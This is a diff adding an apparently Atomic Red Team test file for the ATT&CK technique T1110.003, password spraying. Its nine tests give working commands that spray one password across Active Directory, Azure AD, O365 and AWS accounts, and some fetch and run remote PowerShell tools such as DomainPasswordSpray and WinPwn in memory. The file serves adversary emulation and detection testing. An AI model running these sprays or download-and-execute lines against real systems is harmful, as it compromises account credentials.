@@ -1,0 +1,61 @@
+{
+  "ID": "T1110.003",
+  "Title": "Brute Force: Password Spraying",
+  "Description": "Adversaries attempt a single (or small number of) password against many user accounts in a domain, Azure AD, or cloud environment to identify valid credentials while minimizing the risk of triggering account lockouts.",
+  "atomic_tests": [
+    {
+      "title": "Password Spray all Domain Users",
+      "auto_generated_guid": "90bc2e54-6c84-47a5-9439-0a2a92b4b175",
+      "description": "Attempts to map the IPC$ share on a domain controller using a single password against each user listed in a users.txt file.",
+      "command": "@FOR /F %n in (%temp%\\users.txt) do @echo | set/p=. & @net use %logonserver%\\IPC$ /user:\"%userdomain%\\%n\" \"#{password}\" 1>NUL 2>&1 && @echo [*] %n:#{password} && @net use /delete %logonserver%\\IPC$ > NUL\n"
+    },
+    {
+      "title": "Password Spray (DomainPasswordSpray)",
+      "auto_generated_guid": "263ae743-515f-4786-ac7d-41ef3a0d4b2b",
+      "description": "Downloads and runs the DomainPasswordSpray tool to try a single password against all domain users.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/dafthack/DomainPasswordSpray/94cb72506b9e2768196c8b6a4b7af63cebc47d88/DomainPasswordSpray.ps1' -UseBasicParsing); Invoke-DomainPasswordSpray -Password Spring2017 -Domain #{domain} -Force\n"
+    },
+    {
+      "title": "Password spray all Active Directory domain users with a single password via LDAP against domain controller (NTLM or Kerberos)",
+      "auto_generated_guid": "f14d956a-5b6e-4a93-847f-0c415142f07d",
+      "description": "Fetches all domain users via Get-ADUser and attempts LDAP bind authentication against each using a single password with NTLM or Kerberos.",
+      "command": "if (\"#{auth}\".ToLower() -NotIn @(\"ntlm\",\"kerberos\")) {\n  Write-Host \"Only 'NTLM' and 'Kerberos' auth methods are supported\"\n  exit 1\n}\n\n$DomainUsers = Get-ADUser -LDAPFilter '(&(sAMAccountType=805306368)(!(UserAccountControl:1.2.840.113556.1.4.803:=2)))' -Server #{domain} | Select-Object -ExpandProperty SamAccountName\n\n[System.Reflection.Assembly]::LoadWithPartialName(\"System.DirectoryServices.Protocols\") | Out-Null\n$di = new-object System.DirectoryServices.Protocols.LdapDirectoryIdentifier(\"#{domain}\",389)\n\n$DomainUsers | Foreach-Object {\n  $user = $_\n  $password = '#{password}'\n\n  $credz = new-object System.Net.NetworkCredential($user, $password, \"#{domain}\")\n  $conn = new-object System.DirectoryServices.Protocols.LdapConnection($di, $credz, [System.DirectoryServices.Protocols.AuthType]::#{auth})\n  try {\n    Write-Host \" [-] Attempting ${password} on account ${user}.\"\n    $conn.bind()\n    # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success\n    Write-Host \" [!] ${user}:${password} are valid credentials!\"\n  } catch {\n    Write-Host $_.Exception.Message\n  }\n}\nWrite-Host \"End of password spraying\"\n"
+    },
+    {
+      "title": "Password spray all Azure AD users with a single password",
+      "auto_generated_guid": "a8aa2d3e-1c52-4016-bc73-0f8854cfa80a",
+      "description": "Uses the AzureAD PowerShell module to fetch all Azure AD users and attempts authentication against each with a single password.",
+      "command": "Import-Module -Name AzureAD\n$PWord = ConvertTo-SecureString -String \"#{valid_password}\" -AsPlainText -Force\n$Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList \"#{valid_username}\", $Pword\nConnect-AzureAD -Credential $Credential > $null\n\n($Users = Get-AzureADUser -All $true) > $null\nDisconnect-AzureAD > $null\n$PWord = ConvertTo-SecureString -String \"#{password}\" -AsPlainText -Force\n\n$Users | Foreach-Object {\n  $user = $_.UserPrincipalName\n  $Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList \"$user\", $Pword\n  try {\n    Write-Host \" [-] Attempting #{password} on account ${user}.\"\n    Connect-AzureAD -Credential $Credential 2>&1> $null\n    # if credentials aren't correct, it will break just above and goes into catch block, so if we're here we can display success\n    Write-Host \" [!] ${user}:#{password} are valid credentials!`r`n\"\n    Disconnect-AzureAD > $null\n  } catch {\n    Write-Host \" [-] ${user}:#{password} invalid credentials.`r`n\"\n  }\n}\nWrite-Host \"End of password spraying\"\n"
+    },
+    {
+      "title": "WinPwn - DomainPasswordSpray Attacks",
+      "auto_generated_guid": "5ccf4bbd-7bf6-43fc-83ac-d9e38aff1d82",
+      "description": "Downloads WinPwn and runs its domainpassspray function to perform password spray attacks.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\ndomainpassspray -consoleoutput -noninteractive -emptypasswords"
+    },
+    {
+      "title": "Password Spray Invoke-DomainPasswordSpray Light",
+      "auto_generated_guid": "b15bc9a5-a4f3-4879-9304-ea0011ace63a",
+      "description": "Defines and runs a lightweight password spray function that attempts a single password against a list of users via DirectoryEntry authentication.",
+      "command": "function Invoke-dpsLight ($Password, $userlist) {\n$users = Get-Content $userlist\n$Domain = \"LDAP://\" + ([ADSI]\"\").distinguishedName\nforeach ($User in $users) {\n  $Domain_check = New-Object System.DirectoryServices.DirectoryEntry($Domain, $User, $Password)\n  if ($Domain_check.name -ne $null) {\n    Write-Host -ForegroundColor Green \"Password found for User:$User Password:$Password\"\n  }\n  else { Write-Host \". \" -NoNewline}\n}\nWrite-Host -ForegroundColor green \"Finished\"\n}\nInvoke-dpsLight \"#{password}\" $env:Temp\\usersdpsLight.txt\n"
+    },
+    {
+      "title": "Password Spray Microsoft Online Accounts with MSOLSpray (Azure/O365)",
+      "auto_generated_guid": "f3a10056-0160-4785-8744-d9bd7c12dc39",
+      "description": "Uses the MSOLSpray PowerShell module to spray a single password against a list of Microsoft Online (Azure/O365) accounts.",
+      "command": "import-module \"PathToAtomicsFolder\\..\\ExternalPayloads\\MSOLSpray.ps1\"\nInvoke-MSOLSpray -UserList \"#{user_list}\" -Password \"#{password}\"\n"
+    },
+    {
+      "title": "Password Spray using Kerbrute Tool",
+      "auto_generated_guid": "c6f25ec3-6475-47a9-b75d-09ac593c5ecb",
+      "description": "Uses Kerbrute's passwordspray function to test a single password against a list of usernames via Kerberos.",
+      "command": "cd \"PathToAtomicsFolder\\..\\ExternalPayloads\"\n.\\kerbrute.exe passwordspray --dc #{domaincontroller} -d #{domain} \"PathToAtomicsFolder\\..\\ExternalPayloads\\passwordspray.txt\" password132 "
+    },
+    {
+      "title": "AWS - Password Spray an AWS using GoAWSConsoleSpray",
+      "auto_generated_guid": "9c10d16b-20b1-403a-8e67-50ef7117ed4e",
+      "description": "Clones and runs GoAWSConsoleSpray to spray AWS IAM console credentials against a list of users and passwords.",
+      "command": "cd /tmp\ngit clone git@github.com:WhiteOakSecurity/GoAWSConsoleSpray.git\ncd /tmp/GoAWSConsoleSpray\ngo run main.go GoAWSConsoleSpray -a #{aws_account_id} -u PathToAtomicsFolder/T1110.003/src/aws_users.txt -p PathToAtomicsFolder/T1110.003/src/aws_passwords.txt\n"
+    }
+  ]
+}
